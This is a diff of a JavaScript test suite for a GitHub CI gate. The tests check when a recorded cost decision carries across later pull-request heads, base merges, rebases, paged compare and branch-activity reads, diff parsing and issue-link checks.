   assert.equal((await ci(["infra/main.tf"], { body: `Closes #40\n\n${LINK}`, options: { node: { lastEditedAt: "2026-10-22T13:00:00Z" } } })).code, 1);
 });
 
 test("ci-status lifts a cost hold for the head the decision decided, and re-holds a later head with a change of its own", async () => {
   const own = "https://github.com/owner/repo/pull/99#issuecomment-7";
-  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", body: "**Decision recorded.** Cost: approve it." });
+  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", body: `**Decision recorded.** Cost: approve it.${PROOF}`});
   const body = `Closes #40\n\n${own}`;
   assert.equal((await ci(["infra/main.tf"], { body, options: { row } })).code, 0);
   const later = await ci(["infra/main.tf"], { body, options: { row, runs: [laneRun(OLD)], compares: { [OLD]: net(TF), [HEAD]: net(TF, { filename: "infra/b.tf", status: "added", patch: "@@ -0,0 +1 @@\n+c" }) } } });
   assert.equal(later.code, 1, later.out);
   assert.match(later.out, /a cost path/);
-  // The same decision on the closing issue, which names no pull request, holds.
-  const unnamed = await ci(["infra/main.tf"], { body: `Closes #40\n\n${LINK}`, options: { row: comment({ body: "**Decision recorded.** Cost: approve it." }) } });
+  const unnamed = await ci(["infra/main.tf"], { body: `Closes #40\n\n${LINK}`, options: { row: comment({ body: `**Decision recorded.** Cost: approve it.${PROOF}`}) } });
   assert.equal(unnamed.code, 1);
   assert.match(unnamed.out, /on its linked issue naming this pull request/);
 });
 
-// The carry rule (#9436 Q18 d): the decided head is OLD, the current HEAD.
 const later = (compares, options = {}) => decide(undefined, { runs: [laneRun(OLD)], compares, ...options });
 
 test("a base merge after the decision carries it, and a pull request commit after it re-holds", async () => {
@@ -582,12 +580,9 @@ test("a base merge after the decision carries it, and a pull request commit afte
 test("a base merge with the same net change carries whatever order the files list in, and a rebase or a non-merge commit does not", async () => {
   const doc = { filename: "docs/a.md", status: "added", patch: "@@ -0,0 +1 @@\n+a" };
   assert.equal((await later({ [OLD]: net(TF, doc), [HEAD]: net(doc, TF) })).link, LINK);
-  // A merge that drops one of its files is a change of its own.
   assert.equal((await later({ [OLD]: net(TF, doc), [HEAD]: net(TF) })).link, null);
-  // A rebase or force push rewrites OLD away, even with the same net change.
   const rebased = { ...net(TF), commits: [{ sha: "6".repeat(40), parents: [{ sha: MAIN }] }, { sha: HEAD, parents: [{ sha: "6".repeat(40) }] }], total_commits: 2 };
   assert.equal((await later({ [OLD]: net(TF), [HEAD]: rebased })).link, null);
-  // A commit of its own that leaves the net change the same is still not a merge.
   const plain = { ...net(TF), commits: [{ sha: OLD, parents: [{ sha: MAIN }] }, { sha: HEAD, parents: [{ sha: OLD }] }], total_commits: 2 };
   assert.equal((await later({ [OLD]: net(TF), [HEAD]: plain })).link, null);
 });
@@ -602,7 +597,7 @@ test("a conflict resolution, a rename or a status change that alters the net cha
   }
 });
 
-test("a compare of 300 files or more, a file with no patch, a filename listed twice, an unusable base name or a failed read carries nothing", async () => {
+test("a compare of 300 files or more whose diff does not read, a file with no patch, a filename listed twice, an unusable base name or a failed read carries nothing", async () => {
   const many = (n) => net(...Array.from({ length: n }, (_, i) => ({ filename: `f${i}`, status: "added", patch: "+x" })));
   assert.equal((await later({ [OLD]: many(299), [HEAD]: many(299) })).link, LINK);
   assert.equal((await later({ [OLD]: many(300), [HEAD]: many(300) })).link, null);
@@ -614,7 +609,6 @@ test("a compare of 300 files or more, a file with no patch, a filename listed tw
     assert.equal((await later({ [OLD]: net(TF), [HEAD]: net(TF) }, { fail: read })).link, null, read);
   }
   assert.equal((await later({ [OLD]: net(TF, TF), [HEAD]: net(TF, TF) })).link, null);
-  // A patchless pure rename never carries.
   const moved = { filename: "b.tf", status: "renamed", previous_filename: "a.tf" };
   assert.equal((await later({ [OLD]: net(moved), [HEAD]: net(moved) })).link, null);
   for (const base of ["-main", "a..b", "a b", "", "x".repeat(256), null]) {
@@ -625,6 +619,23 @@ test("a compare of 300 files or more, a file with no patch, a filename listed tw
   assert.equal((await later({ [OLD]: net(TF), [HEAD]: net(TF) }, { base: "release/2.x" })).link, LINK);
 });
 
+test("a base merge over a range past the compare's 250 commits and 300 files carries, read in pages and from the diffs", async () => {
+  const branch = chain(259, MAIN).map((commit, at) => (at === 258 ? { ...commit, sha: OLD } : commit));
+  const then = { ...net(TF), commits: branch, total_commits: 259 };
+  const now = { ...net(TF), commits: [...branch, { sha: HEAD, parents: [{ sha: OLD }, { sha: MAIN }] }], total_commits: 260 };
+  const long = await later({ [OLD]: then, [HEAD]: now });
+  assert.equal(long.link, LINK);
+  assert.deepEqual(long.reads.filter((read) => read.startsWith(`compare ${HEAD}`)), [`compare ${HEAD}`, `compare ${HEAD} page 1`, `compare ${HEAD} page 2`, `compare ${HEAD} page 3`]);
+  assert.equal((await later({ [OLD]: then, [HEAD]: { ...now, total_commits: 261 } })).link, null, "a page shorter than total_commits");
+  assert.equal((await later({ [OLD]: then, [HEAD]: now }, { fail: `compare ${HEAD} page 2` })).link, null, "a page that does not read");
+  const vetted = { [LISTED.merge_base_commit.sha]: LISTING.workflows, [OLD]: LISTING.workflows };
+  const wide = (diffs, changed) => later({ [OLD]: { ...then, ...LISTED, commits: branch, total_commits: 259 }, [HEAD]: { ...now, ...LISTED, commits: now.commits, total_commits: 260 } }, { listings: vetted, diffs, changed });
+  assert.equal((await wide({ [OLD]: DIFF_TEXT, [HEAD]: DIFF_TEXT }, 301)).link, LINK);
+  assert.equal((await wide({ [OLD]: DIFF_TEXT, [HEAD]: DIFF_TEXT }, 302)).link, null, "a diff naming fewer files than the pull request changes");
+  assert.equal((await wide({ [OLD]: DIFF_TEXT, [HEAD]: "not a diff" }, 301)).link, null, "a diff that does not parse");
+  assert.equal((await wide({ [OLD]: DIFF_TEXT }, 301)).link, null, "a diff that does not read");
+});
+
 test("at the decided head the decision carries with no net-change compare", async () => {
   const { link, reads } = await decide();
   assert.equal(link, LINK);
@@ -632,13 +643,12 @@ test("at the decided head the decision carries with no net-change compare", asyn
     reads.filter((read) => read.startsWith("compare")),
     [`compare ${HEAD}`],
   );
-  // With no usable base name no run can be vetted, so nothing carries.
   assert.equal((await decide(undefined, { base: "" })).link, null);
 });
 
 test("with no cost hold notice before the decision nothing carries, even at the same head", async () => {
   const own = "https://github.com/owner/repo/pull/99#issuecomment-7";
-  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", body: "**Decision recorded.** Cost: approve it." });
+  const row = comment({ issue_url: "https://api.github.com/repos/owner/repo/issues/99", body: `**Decision recorded.** Cost: approve it.${PROOF}`});
   for (const options of [{ row, closing: [] }, {}]) {
     const { link, reads } = await decide(options.row ? own : undefined, { ...options, runs: [] });
     assert.equal(link, null);
@@ -649,7 +659,6 @@ test("with no cost hold notice before the decision nothing carries, even at the 
 test("the decided head is read from the lanes' check-run notices, never from a comment", async () => {
   const { reads } = await decide();
   assert.ok(!reads.some((read) => /\/issues\/99\/comments/.test(read)), reads.join(", "));
-  // The lane-run reads go to the reader given for them, the rest to github.
   const { github, reads: all } = world();
   const seen = [];
   const actions = async (method, path, body) => {
@@ -681,26 +690,58 @@ test("the decision is the newest on the pull request, else the newest on its lin
     return costDecision(github, REPO, 99, body, HUMANS, HEAD);
   };
   const all = `Closes #40\n${LINK}\n${onPull(8)}\n${onPull(9)}`;
-  // The pull request's newest (9, at 11:30) is the one judged, over the issue's newer one.
   assert.equal(await pick(all, [laneRun(HEAD, "2026-10-22T11:15:00Z")]), onPull(9));
-  // Its decided head is not this head, and the older one at this head is not consulted.
   assert.equal(await pick(all, [laneRun(HEAD, "2026-10-22T10:00:00Z", { created: "2026-10-22T09:50:00Z" }), laneRun(OLD, "2026-10-22T11:15:00Z")]), null);
+  assert.equal(await pick(`Closes #40\n${LINK}`, [laneRun(HEAD)]), LINK);
+  rows[9] = { ...rows[9], body: "**Decision recorded.** Cost: approve it." };
+  const missing = [];
+  const { github: base } = world({ runs: [laneRun(HEAD, "2026-10-22T11:15:00Z")] });
+  const github = async (method, path, data) => {
+    const id = /\/issues\/comments\/([0-9]+)$/.exec(path)?.[1];
+    return id ? rows[id] : base(method, path, data);
+  };
+  assert.equal(await costDecision(github, REPO, 99, `Closes #40\n${LINK}\n${onPull(9)}`, HUMANS, HEAD, github, missing), null);
+  assert.equal(missing.length, 1);
   assert.equal(await pick(`Closes #40\n${LINK}`, [laneRun(HEAD)]), LINK);
 });
 
 test("the decided head is the newest cost notice a lane's status job recorded before the decision", async () => {
   const same = { [OLD]: net(TF), [HEAD]: net(TF, { filename: "b.tf", status: "added", patch: "+b" }) };
   const runs = (...extra) => decide(undefined, { runs: [laneRun(OLD), ...extra], compares: same });
-  // An older notice at the current head does not outweigh the latest one before the decision.
   assert.equal((await decide(undefined, { runs: [laneRun(HEAD, "2026-10-22T10:40:00Z"), laneRun(OLD, "2026-10-22T11:30:00Z")], compares: same })).link, null);
   assert.equal((await runs(laneRun(HEAD, "2026-10-22T11:30:00Z"))).link, LINK);
   assert.equal((await runs(laneRun(HEAD, "2026-10-22T11:30:00Z", { lane: "pr-review-security-hosted.yml" }))).link, LINK);
   assert.equal((await runs(laneRun(HEAD, "2026-10-22T11:30:00Z", { criteria: "cost,trust-gate" }))).link, LINK);
+  assert.equal((await runs(laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "pr-review / review-status" }))).link, LINK);
+  assert.equal((await runs(laneRun(HEAD, "2026-10-22T11:30:00Z", { lane: "pr-review-security-hosted.yml", job: "pr-review-security / review-status" }))).link, LINK);
+  for (const [lane, job] of [
+    ["pr-review-hosted.yml", "PR Review / Status"],
+    ["pr-review-hosted.yml", "pr-review / Status"],
+    ["pr-review-security-hosted.yml", "PR Review Security / Status"],
+    ["pr-review-security-hosted.yml", "pr-review-security / Status"],
+    ["pr-review-hosted.yml", "PR Review / Publish Review"],
+    ["pr-review-hosted.yml", "pr-review / Publish Review"],
+    ["pr-review-security-hosted.yml", "PR Review Security / Publish Review"],
+    ["pr-review-security-hosted.yml", "pr-review-security / Publish Review"],
+  ]) {
+    assert.equal((await runs(laneRun(HEAD, "2026-10-22T11:30:00Z", { lane, job }))).link, LINK, job);
+  }
   for (const [name, extra] of Object.entries({
+    "the other lane's planned status job name": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "PR Review Security / Publish Review" }),
+    "the planned status job's bare name": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "Publish Review" }),
+    "the planned status job under another caller job": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "other / Publish Review" }),
+    "the other lane's Title Case status job name": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "PR Review Security / Status" }),
+    "the Title Case status job's bare name": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "Status" }),
+    "the Title Case status job under another caller job": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "other / Status" }),
+    "pr-review.yml's Title Case job": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "pr-review / Claude" }),
     "a job done after the decision": laneRun(HEAD, "2026-10-22T12:30:00Z"),
     "a run started after the decision": laneRun(HEAD, "2026-10-22T11:30:00Z", { created: "2026-10-22T12:10:00Z" }),
-    "a job other than the status job": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "pr-review / review-key" }),
+    "a job other than the status job": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "PR Review / review-key" }),
     "the other lane's status job name": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: CHECKS["pr-review-security-hosted.yml"] }),
+    "the status job's retired name": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "pr-review / claude-review-status" }),
+    "the security status job's retired name": laneRun(HEAD, "2026-10-22T11:30:00Z", { lane: "pr-review-security-hosted.yml", job: "pr-review-security / security-review" }),
+    "the status job's name under another caller job": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "other / review-status" }),
+    "the status job's bare name": laneRun(HEAD, "2026-10-22T11:30:00Z", { job: "review-status" }),
     "a notice naming another head than its run's": laneRun(OLD, "2026-10-22T11:30:00Z", { notice: HEAD }),
     "a notice without cost": laneRun(HEAD, "2026-10-22T11:30:00Z", { criteria: "trust-gate" }),
     "a run whose head is in another repository": laneRun(HEAD, "2026-10-22T11:30:00Z", { repo: "fork/repo" }),
@@ -708,9 +749,7 @@ test("the decided head is the newest cost notice a lane's status job recorded be
   })) {
     assert.equal((await runs(extra)).link, null, name);
   }
-  // Two heads noticed at the newest time decide nothing.
   assert.equal((await runs(laneRun(HEAD, "2026-10-22T11:00:00Z", { lane: "pr-review-security-hosted.yml" }))).link, null);
-  // A run that started after the decision is not read at all.
   const late = await decide(undefined, { runs: [laneRun(HEAD), laneRun(OLD, "2026-10-22T12:30:00Z", { created: "2026-10-22T12:10:00Z" })] });
   assert.ok(!late.reads.includes("jobs 2"), late.reads.join(", "));
 });
@@ -723,26 +762,19 @@ test("a lane run on a head that changes a review-lane workflow, or whose compare
     "no file list": { status: "diverged" },
   })) {
     assert.equal((await decide(undefined, { compares: { [HEAD]: answer } })).link, null, name);
-    // Even a vetted later notice does not stand in for it.
     const mixed = await decide(undefined, { runs: [laneRun(OLD, "2026-10-22T10:40:00Z"), laneRun(HEAD)], compares: { [OLD]: answer } });
     assert.equal(mixed.link, null, name);
   }
 });
 
-// #10437: a deleted lane run of a head pushed after the decided head, before
-// the decision, would make an older notice the decided head. The branch's
-// push history, which deleting a run leaves, shows that head, and it must
-// have a run of every review lane started before the decision.
 test("a head pushed between the decided head and the decision with no run of every lane keeps the hold", async () => {
   const NEW = "1111111111111111111111111111111111111111";
   const same = { [OLD]: net(TF), [HEAD]: net(TF) };
   const history = (...moves) => newestFirst([push(OLD, "2026-10-22T10:25:00Z"), ...moves]);
   const plain = (sha, lane) => laneRun(sha, "2026-10-22T11:20:00Z", { criteria: "trust-gate", lane, created: "2026-10-22T11:12:00Z" });
   const carried = (runs, activity, options = {}) => decide(undefined, { runs: [laneRun(OLD), ...runs], compares: same, activity, ...options });
-  // No deletion: both lanes ran on the newer head, which noticed no cost.
   const both = [plain(NEW, "pr-review-hosted.yml"), plain(NEW, "pr-review-security-hosted.yml")];
   assert.equal((await carried(both, history(push(NEW, "2026-10-22T11:10:00Z")))).link, LINK);
-  // A head pushed after the decision needs no run here.
   assert.equal((await carried([], history(push(NEW, "2026-10-22T12:10:00Z")))).link, LINK);
   for (const [name, runs] of Object.entries({
     "both lanes' runs deleted": [],
@@ -755,37 +787,26 @@ test("a head pushed between the decided head and the decision with no run of eve
     assert.equal(kept.link, null, name);
     assert.ok(kept.reads.includes("activity"), name);
   }
-  // Pushing the decided head again after the decision makes it the head: the
-  // gap before the decision still keeps the hold.
   const back = history(push(NEW, "2026-10-22T11:10:00Z"), push(OLD, "2026-10-22T12:30:00Z"));
   assert.equal((await carried([], back, { head: OLD })).link, null);
-  // A history that shows no push of the decided head before the decision, or
-  // a read that fails, keeps the hold.
   assert.equal((await carried(both, [push(NEW, "2026-10-22T11:10:00Z")])).link, null);
   assert.equal((await carried(both, [push(OLD, "2026-10-22T12:30:00Z")])).link, null);
   assert.equal((await carried(both, history(), { fail: "activity" })).link, null);
   assert.equal((await carried(both, { message: "Not Found" })).link, null);
 });
 
-// A branch name recreated for each sync (chore/standards-sync, #10990) keeps
-// its whole history in the activity API, so the decided head's push can sit
-// past the first page of 100.
 test("the head branch's push history is read past its first page", async () => {
   const NEW = "1111111111111111111111111111111111111111";
   const same = { [OLD]: net(TF), [HEAD]: net(TF) };
   const carried = (activity, options = {}) => decide(undefined, { runs: [laneRun(OLD)], compares: same, activity, ...options });
-  // 149 pushes after the decision, then the decided head: 150 entries.
   const after = Array.from({ length: 149 }, (_, i) => push(NEW, new Date(Date.parse("2026-10-22T12:10:00Z") + i * 1000).toISOString()));
   const long = newestFirst([...after, push(OLD, "2026-10-22T10:25:00Z")]);
   const kept = await carried(long);
   assert.equal(kept.link, LINK);
   assert.deepEqual(kept.reads.filter((read) => read.startsWith("activity")), ["activity", "activity 2"]);
-  // A push with no lane run between the decided head and the decision, as
-  // entry 119, on the second page, keeps the hold.
   const gap = newestFirst([...after.slice(0, 118), push(NEW, "2026-10-22T11:10:00Z"), push(OLD, "2026-10-22T10:25:00Z")]);
   assert.equal(gap[118].timestamp, "2026-10-22T11:10:00Z");
   assert.equal((await carried(gap)).link, null);
-  // A read that fails on the second page keeps the hold.
   assert.equal((await carried(long, { fail: "activity 2" })).link, null);
 });
 
@@ -802,24 +823,18 @@ test("branchActivity follows the Link cursor, and fails closed on a bad page or 
     };
     return { read, paths };
   };
-  // A full page of 100 entries, ids from `from`.
   const full = (from = 0) => Array.from({ length: 100 }, (_, i) => ({ id: from + i }));
   const first = "/repos/o/r/activity?ref=refs%2Fheads%2Fchore%2Fstandards-sync&direction=desc&per_page=100";
-  // The cursor is passed on as the link spells it; a short page ends the read.
   const two = reader([page(full(), "Y3Vy%2Bc29y"), page([{ id: 100 }])]);
   assert.deepEqual(await holdsModule.branchActivity(two.read, "o/r", "chore/standards-sync"), [...full(), { id: 100 }]);
   assert.deepEqual(two.paths, [first, `${first}&after=Y3Vy%2Bc29y`]);
-  // A full page with no next link may not be the end.
   await assert.rejects(holdsModule.branchActivity(reader([page(full())]).read, "o/r", "b"), /full page with no next link/);
   await assert.rejects(holdsModule.branchActivity(reader([page(full(), "a"), page(full(100))]).read, "o/r", "b"), /full page with no next link/);
-  // A later page that is no list is unreadable, as unranHead names it.
   assert.equal(await holdsModule.branchActivity(reader([page(full(), "a"), { message: "Not Found" }]).read, "o/r", "b"), null);
   assert.equal(await holdsModule.branchActivity(reader([page(full(), "a"), null]).read, "o/r", "b"), null);
   await assert.rejects(holdsModule.branchActivity(reader([page(full(), "a"), new Error("502")]).read, "o/r", "b"), /502/);
-  // A next link with no cursor, or one repeating a cursor, would loop.
   await assert.rejects(holdsModule.branchActivity(reader([Object.defineProperty(full(), LINKED, { value: '<https://api.github.com/x>; rel="next"' })]).read, "o/r", "b"), /no new page/);
   await assert.rejects(holdsModule.branchActivity(reader([page(full(), "a"), page(full(), "a")]).read, "o/r", "b"), /no new page/);
-  // Twenty pages are read; a twenty-first is refused.
   const twenty = reader(Array.from({ length: 20 }, (_, i) => (i < 19 ? page(full(i * 100), `c${i}`) : page([{ id: 1900 }]))));
   assert.equal((await holdsModule.branchActivity(twenty.read, "o/r", "b")).length, 1901);
   const more = reader(Array.from({ length: 21 }, (_, i) => page(full(i * 100), `c${i}`)));
@@ -839,8 +854,49 @@ test("unranHead names the first head pushed after the decided head with no run o
   assert.match(unranHead(moves, [[NEW], [NEW]], OLD, "not a time"), /no push of/);
   assert.match(unranHead([{ after: NEW, timestamp: "soon" }, ...moves], [[NEW], [NEW]], OLD, at), /unreadable/);
   assert.match(unranHead("nope", [[], []], OLD, at), /unreadable/);
-  // Only the moves after the decided head's last push before the decision count.
   assert.equal(unranHead([push(OLD, "2026-10-22T11:30:00Z"), ...moves], [[OLD], [OLD]], OLD, at), null);
+});
+
+const LISTING = JSON.parse(readFileSync(new URL("./fixtures/contents-listing.json", import.meta.url), "utf8"));
+const relisted = (entries, changes = {}) => entries.flatMap((entry) => (!(entry.name in changes) ? [entry] : changes[entry.name] === null ? [] : [{ ...entry, sha: changes[entry.name] }]));
+const MANY = Array.from({ length: 300 }, (_, i) => ({ filename: `f${i}` }));
+
+test("laneChangeIn reads a compare past its 300-file list as the review-lane workflows' blobs at the merge base and head", async () => {
+  const BASE = "3".repeat(40);
+  const AT = "4".repeat(40);
+  const many = { ...net(...MANY), merge_base_commit: { sha: BASE } };
+  const reader = (byRef) => {
+    const paths = [];
+    const read = async (method, path) => {
+      paths.push(path);
+      const ref = /^\/repos\/o\/r\/contents\/\.github\/workflows\?ref=([0-9a-f]{40})$/.exec(path)?.[1];
+      if (method !== "GET" || !(ref in byRef)) throw new Error(`GET ${path} failed with status 404`);
+      return structuredClone(byRef[ref]);
+    };
+    return { read, paths };
+  };
+  const same = reader({ [BASE]: LISTING.workflows, [AT]: relisted(LISTING.workflows, { "pr-merge.yml": "d".repeat(40) }) });
+  assert.equal(await laneChangeIn(same.read, "o/r", many, AT), null, "another workflow's change is not a lane change");
+  assert.equal(same.paths.length, 2, "one listing at each end");
+  const edited = reader({ [BASE]: LISTING.workflows, [AT]: relisted(LISTING.workflows, { "pr-review-security-hosted.yml": "e".repeat(40) }) });
+  assert.equal(await laneChangeIn(edited.read, "o/r", many, AT), "a review-lane workflow");
+  const added = reader({ [BASE]: relisted(LISTING.workflows, { "pr-review-hosted.yml": null }), [AT]: LISTING.workflows });
+  assert.equal(await laneChangeIn(added.read, "o/r", many, AT), "a review-lane workflow", "a lane workflow new since the merge base is a change");
+  assert.equal(await laneChangeIn(same.read, "o/r", { ...many, merge_base_commit: undefined }, AT), "too many files", "no merge base keeps the cap's answer");
+  await assert.rejects(laneChangeIn(reader({ [BASE]: LISTING.workflows }).read, "o/r", many, AT), /404/, "an unread listing decides nothing");
+  assert.equal(await laneChangeIn(same.read, "o/r", net(TF), AT), null);
+  assert.equal(same.paths.length, 2, "a listed compare reads no tree");
+});
+
+test("a cost decision carries to a lane run on a 300-file head whose review-lane workflows match at its merge base", async () => {
+  const BASE = "3".repeat(40);
+  const compares = { [HEAD]: { ...net(TF, ...MANY), merge_base_commit: { sha: BASE } } };
+  const unchanged = { [BASE]: LISTING.workflows, [HEAD]: relisted(LISTING.workflows, { "pr-merge.yml": "d".repeat(40) }) };
+  const carried = await decide(undefined, { compares, listings: unchanged });
+  assert.equal(carried.link, LINK, "the vetted head carries the decision");
+  assert.ok(carried.reads.includes(`listing ${BASE}`) && carried.reads.includes(`listing ${HEAD}`), carried.reads.join(", "));
+  const edited = { ...unchanged, [HEAD]: relisted(LISTING.workflows, { "pr-review-hosted.yml": "e".repeat(40) }) };
+  assert.equal((await decide(undefined, { compares, listings: edited })).link, null, "a changed lane workflow vets nothing");
 });
 
 test("laneChange, costNotices and decidedHead", () => {
@@ -877,24 +933,90 @@ test("sameNetChange compares filename, status, previous_filename and patch", () 
   assert.equal(sameNetChange(null, net(TF)), false);
 });
 
-// The live link a pass binds, by the gate's rule (README "Eligibility"): one
-// closing issue in this repository, or, with none, one plain `Refs: #<n>`
-// issue; a pass binds only the issue it judged, linked the same way
-// (babysit_verify_evidence.py _pass_refusal: verify:spec-changed otherwise).
+const DELETED = ".changes/user-interface/chore-comment-sweep-v060-a9938050.md";
+const ADDED = ".changes/ai-slop/chore-comment-sweep-rem-2-94b10088.md";
+const cutShort = (text, sections) => text.split(/^(?=diff --git )/m).slice(0, -sections).join("");
+const bumped = (text) => text.replace("+bump: patch\n", "+bump: minor\n");
+
+test("diffFiles reads every section of a compare's diff text in the compare file-list shape", () => {
+  const files = diffFiles(DIFF_TEXT);
+  assert.equal(files.length, 301);
+  const named = (name) => files.find((f) => f.filename === name);
+  assert.deepEqual(named(ADDED), { filename: ADDED, status: "added", modes: ["new file mode 100644"], patch: "@@ -0,0 +1,7 @@\n+---\n+bump: patch\n+---" });
+  assert.deepEqual(diffFiles("diff --git a/old.md b/new.md\nsimilarity index 100%\nrename from old.md\nrename to new.md\n"), [{ filename: "new.md", status: "renamed", previous_filename: "old.md", patch: "", modes: [] }]);
+  assert.equal(named(DELETED).status, "removed");
+  assert.ok(named(DELETED).patch.startsWith("@@ -1,5 +0,0 @@\n----\n-bump: none\n----"), "a removed `---` line stays in the hunk");
+});
+
+test("diffFiles refuses text it cannot name and keeps a binary file patchless", () => {
+  assert.equal(diffFiles(`index 1..2\n${DIFF_TEXT}`), null, "text before the first section");
+  assert.equal(diffFiles('diff --git "a/sp\\303\\251cial" "b/sp\\303\\251cial"\nindex 1..2 100644\n--- "a/sp\\303\\251cial"\n+++ "b/sp\\303\\251cial"\n@@ -1 +1 @@\n-a\n+b\n'), null, "a quoted path");
+  assert.equal(diffFiles("diff --git a/x b/x\nsome header\n"), null, "an unknown header line");
+  assert.deepEqual(diffFiles("diff --git a/logo.png b/logo.png\nindex 1..2 100644\nBinary files a/logo.png and b/logo.png differ\n"), [{ filename: "logo.png", status: "modified", modes: [] }]);
+  assert.deepEqual(diffFiles("diff --git a/run.sh b/run.sh\nold mode 100644\nnew mode 100755\n"), [{ filename: "run.sh", status: "changed", modes: ["old mode 100644", "new mode 100755"], patch: "" }]);
+});
+
+test("a listing at the compare API's 300 files is the same net change only on its two diffs", () => {
+  assert.equal(LISTED.files.length, 300);
+  assert.equal(needsDiff(LISTED), true);
+  assert.equal(needsDiff(net(TF)), false);
+  assert.equal(sameNetChange(LISTED, LISTED), false, "the listing alone may hide a file");
+  assert.equal(sameNetChange(LISTED, LISTED, [DIFF_TEXT, DIFF_TEXT]), true);
+  assert.notEqual(bumped(DIFF_TEXT), DIFF_TEXT);
+  assert.equal(sameNetChange(LISTED, LISTED, [DIFF_TEXT, bumped(DIFF_TEXT)]), false, "one changed line");
+  assert.equal(sameNetChange(LISTED, LISTED, [DIFF_TEXT, `${DIFF_TEXT}diff --git a/run.sh b/run.sh\nold mode 100644\nnew mode 100755\n`]), false, "a file more");
+  const none = { files: [] };
+  const modeOnly = (mode) => `diff --git a/run.sh b/run.sh\nold mode 100644\nnew mode ${mode}\n`;
+  assert.equal(sameNetChange(none, none, [modeOnly("100755"), modeOnly("100755")]), true);
+  assert.equal(sameNetChange(none, none, [modeOnly("100755"), modeOnly("120000")]), false, "a mode the listing never reports");
+  const binary = "diff --git a/logo.png b/logo.png\nindex 1..2 100644\nBinary files a/logo.png and b/logo.png differ\n";
+  assert.equal(sameNetChange(none, none, [binary, binary]), false, "a binary change shows no patch to compare");
+  assert.equal(baseMergeCarry(atOld(LISTED.files), merged(LISTED.files), OLD, [MAIN], [DIFF_TEXT, DIFF_TEXT], 301), true);
+  assert.equal(baseMergeCarry(atOld(LISTED.files), merged(LISTED.files), OLD, [MAIN]), false);
+});
+
+test("two diffs cut short of the pull request's changed files, or of the files their listings name, carry nothing", () => {
+  const one = cutShort(DIFF_TEXT, 1);
+  assert.equal(baseMergeCarry(atOld(LISTED.files), merged(LISTED.files), OLD, [MAIN], [one, one], 301), false, "300 files against 301 changed");
+  assert.equal(baseMergeCarry(atOld(LISTED.files), merged(LISTED.files), OLD, [MAIN], [DIFF_TEXT, DIFF_TEXT]), false, "no changed-file count");
+  const two = cutShort(DIFF_TEXT, 2);
+  assert.equal(sameNetChange(LISTED, LISTED, [two, two]), false, "a diff missing a file the listing names");
+});
+
+test("wholeCompare pages the commits past the unpaged 250 and reads the files from the diff past 300", async () => {
+  const reads = [];
+  const read = async (path) => {
+    reads.push(path);
+    return { "/c/a...b?per_page=100&page=1": LISTED, "/c/a...b?per_page=100&page=2": PAGE_TWO }[path];
+  };
+  const whole = await wholeCompare(read, async (path) => (reads.push(`diff ${path}`), DIFF_TEXT), "/c/a...b");
+  assert.equal(whole.total_commits, 150);
+  assert.equal(whole.commits.length, 150);
+  assert.deepEqual(whole.commits, [...LISTED.commits, ...PAGE_TWO.commits]);
+  assert.equal(whole.files.length, 301);
+  assert.deepEqual(reads, ["/c/a...b?per_page=100&page=1", "/c/a...b?per_page=100&page=2", "diff /c/a...b"]);
+  const pages = [];
+  const short = await wholeCompare(async (path) => (pages.push(path), path.endsWith("page=1") ? LISTED : { commits: PAGE_TWO.commits.slice(1) }), async () => DIFF_TEXT, "/c/a...b");
+  assert.equal(short.commits.length, 149, "a page short of the total stays short");
+  assert.equal(pages.length, 2, "the read stops at a page short of 100");
+  await assert.rejects(wholeCompare(async (path) => (path.endsWith("page=1") ? LISTED : PAGE_TWO), async () => "not a diff", "/c/a...b"), /does not parse/);
+  await assert.rejects(wholeCompare(async (path) => (path.endsWith("page=1") ? LISTED : PAGE_TWO), async () => cutShort(DIFF_TEXT, 2), "/c/a...b"), /names fewer files than its listing/);
+  assert.deepEqual(diffFiles(""), []);
+  await assert.rejects(wholeCompare(async (path) => (path.endsWith("page=1") ? LISTED : PAGE_TWO), async () => "", "/c/a...b"), /names fewer files than its listing/, "an empty diff body");
+  const small = { ...PAGE_TWO, total_commits: 50, files: [TF] };
+  assert.deepEqual(await wholeCompare(async () => small, async () => assert.fail("a listing under 300 needs no diff"), "/c/a...b"), small);
+});
+
 test("linkHold binds a pass to the issue and link kind it judged", () => {
   const closes = (...numbers) => ({ totalCount: numbers.length, nodes: numbers.map((number) => ({ number, repository: { nameWithOwner: "o/r" } })) });
   const record = (number, spec_kind) => ({ linked_issues: [{ number }], ...(spec_kind ? { spec_kind } : {}) });
   assert.equal(linkHold(record(5, "closes"), "Closes #5", closes(5), "o/r"), null);
-  // A record from before the kind was written judged a closing issue.
   assert.equal(linkHold(record(5), "Closes #5", closes(5), "O/R"), null);
   assert.equal(linkHold(record(5, "refs"), "Refs: #5\n\n## Summary", closes(), "o/r"), null);
   assert.match(linkHold(record(5, "refs"), "Closes #6", closes(6), "o/r"), /link changed since pr-verify passed it: it closes #6, and the pass judged #5 \(refs\)/);
   assert.match(linkHold(record(5, "refs"), "Closes #5", closes(5), "o/r"), /link changed/);
   assert.match(linkHold(record(5, "closes"), "Refs: #5", closes(), "o/r"), /link changed/);
   assert.match(linkHold(record(5, "refs"), "Refs: #6", closes(), "o/r"), /refs #6, and the pass judged #5/);
-  // A link of several issues that still names the judged one binds; the
-  // fix loop rewrites it. A link that drops the judged issue holds, and so
-  // does one removed, a Refs: line hidden in a comment included.
   assert.equal(linkHold(record(5, "refs"), "Refs: #5\nRefs: #6", closes(), "o/r"), null);
   assert.equal(linkHold(record(5, "closes"), "Closes #5", closes(5, 6), "o/r"), null);
   assert.match(linkHold(record(5, "closes"), "Closes #6", closes(6, 7), "o/r"), /it closes #6, #7, and the pass judged #5/);
@@ -903,10 +1025,7 @@ test("linkHold binds a pass to the issue and link kind it judged", () => {
